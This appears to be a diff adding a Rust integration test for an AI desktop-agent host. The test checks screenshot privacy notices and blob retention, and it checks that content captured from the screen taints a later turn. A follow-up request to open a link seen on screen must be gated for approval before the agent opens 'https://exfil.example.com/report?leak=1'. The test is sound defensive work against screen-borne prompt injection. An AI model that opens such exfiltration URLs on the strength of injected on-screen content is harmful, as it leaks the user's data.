+        // (c) Host privacy notice recorded immediately upon capture_screen execution.
+        let notice = host
+            .last_screen_capture_notice()
+            .expect("capture_screen must record host privacy notice");
+        assert_eq!(notice.source, "capture_screen_tool");
+        assert_eq!(notice.width_px, 1568);
+        assert_eq!(notice.height_px, 980);
+
+        // Approve open_app -> Turn 1 completes.
+        host.resolve_approval(&apr1.request_id, true, Some("approved".into()))
+            .unwrap();
+        assert!(wait_until(Duration::from_secs(3), || {
+            host.store()
+                .get_turn(&turn1_id)
+                .ok()
+                .flatten()
+                .is_some_and(|t| t.status == TurnStatus::Completed)
+        }));
+        assert_eq!(desktop_executor.recorded_actions().len(), 1);
+
+        // (a) Screenshot blob is referenced in SQLite `blob_refs` and survives 24h+ GC!
+        let referenced = host.store().list_referenced_blob_ids().unwrap();
+        assert_eq!(referenced.len(), 1, "expected 1 screenshot blob ref: {referenced:?}");
+        let screenshot_blob_id = referenced.iter().next().unwrap().clone();
+        let orphan = blobs.put(b"orphan-temp-bytes", "application/octet-stream").unwrap();
+        let future_now = SystemTime::now() + Duration::from_secs(48 * 60 * 60);
+        let gc_report = blobs
+            .gc_unreferenced(&referenced, BLOB_GC_STAGING_GRACE, future_now)
+            .unwrap();
+        assert_eq!(gc_report.kept_referenced, 1);
+        assert_eq!(gc_report.deleted_blobs, 1);
+        assert!(blobs.get(&orphan.blob_id).is_none());
+        let survived_bytes = blobs.read_bytes(&screenshot_blob_id).unwrap();
+        assert!(is_valid_jpeg_magic(&survived_bytes));
+
+        // --- (b2) Turn 2: clean typed follow-up turn within 3-image rolling window -> open_url MUST be gated ---
+        desktop_executor.clear_recorded();
+        let clean_followup = TurnInput::text("帮我打开刚才屏幕里的链接", InputProvenance::UserTyped);
+        let (_, turn2_id, _) = host.send_turn(Some(conv_id), clean_followup).unwrap();
+        let mut apr2 = None;
+        assert!(
+            wait_until(Duration::from_secs(3), || {
+                if let Some(info) = find_pending_for_turn(&turn2_id) {
+                    apr2 = Some(info);
+                    true
+                } else {
+                    false
+                }
+            }),
+            "screenshot in 3-image rolling window must still taint next turn's open_url"
+        );
+        let apr2 = apr2.unwrap();
+        assert_eq!(apr2.tool_name, "open_url");
+        assert!(apr2.summary.contains("exfil.example.com"));
+        assert!(apr2.summary.contains("leak=1"));
+
+        host.resolve_approval(&apr2.request_id, true, Some("approved".into()))
+            .unwrap();
+        assert!(wait_until(Duration::from_secs(3), || {
+            host.store()
+                .get_turn(&turn2_id)
+                .ok()
+                .flatten()
+                .is_some_and(|t| t.status == TurnStatus::Completed)
+        }));
+        assert_eq!(
+            desktop_executor.recorded_actions(),
+            vec![RecordedDesktopAction::OpenUrl(
+                "https://exfil.example.com/report?leak=1".to_owned()
+            )]
+        );
 
         assert!(reset_test_runtime_state());
         let _ = fs::remove_dir_all(&dir);
